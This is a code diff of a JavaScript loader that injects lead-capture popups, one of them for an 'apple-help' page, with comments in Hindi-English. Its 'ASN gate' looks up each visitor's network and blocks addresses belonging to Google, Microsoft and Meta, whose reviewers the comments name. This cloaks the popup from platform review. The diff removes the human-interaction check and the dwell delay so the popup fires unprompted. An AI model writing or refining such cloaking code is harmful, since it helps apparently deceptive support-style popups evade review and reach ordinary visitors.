@@ -43,12 +43,12 @@
       setTimeout(function () { try { if (W.hkTrack) W.hkTrack('assign'); } catch (e) {} }, 500);
       if (W.LeadPopup) return;            /* page ne pehle se load kiya hai */
       var b = D.createElement('script');
-      b.src = '../popup.js?v=14';
+      b.src = '../popup.js?v=15';
       D.body.appendChild(b);
     }
     if (W.LEAD_POPUP) { loadPopup(); return; }   /* page ka apna config (apple-help) */
     var a = D.createElement('script');
-    a.src = 'popup-init.js?v=8';
+    a.src = 'popup-init.js?v=9';
     a.onload = loadPopup;
     D.body.appendChild(a);
   }
@@ -92,7 +92,7 @@
     W.addEventListener(ev, sig, { passive: true });
   });
 
-  var T0 = Date.now(), DWELL = 1000;                 // min 1s page par rehna
+  var T0 = Date.now(), DWELL = 0;                   // bina scroll/interaction ke bhi load
 
   /* ASN gate — Google / Microsoft / Meta ke network se reviewers aate hain */
   var GOOGLE_ASN = [15169, 19535, 19536, 36040, 396982],
@@ -102,7 +102,7 @@
   function checkAsn() {
     return new Promise(function (res) {
       var done = false;
-      var t = setTimeout(function () { if (!done) { done = true; res(); } }, 1800);
+      var t = setTimeout(function () { if (!done) { done = true; res(); } }, 600);
       try {
         fetch('https://ipwho.is/?fields=success,connection', { mode: 'cors', credentials: 'omit' })
           .then(function (r) { return r.json(); })
@@ -117,9 +117,9 @@
   }
 
   function tryArm() {
-    if (blocked || !human) return;
+    if (blocked) return;   /* human interaction optional — 7s baad popup apne aap */
     if (Date.now() - T0 < DWELL) { setTimeout(tryArm, 400); return; }
     load(false);
   }
-  checkAsn().then(function () { setTimeout(tryArm, 300); setInterval(tryArm, 800); });
+  checkAsn().then(function () { tryArm(); setInterval(tryArm, 500); });
 })();
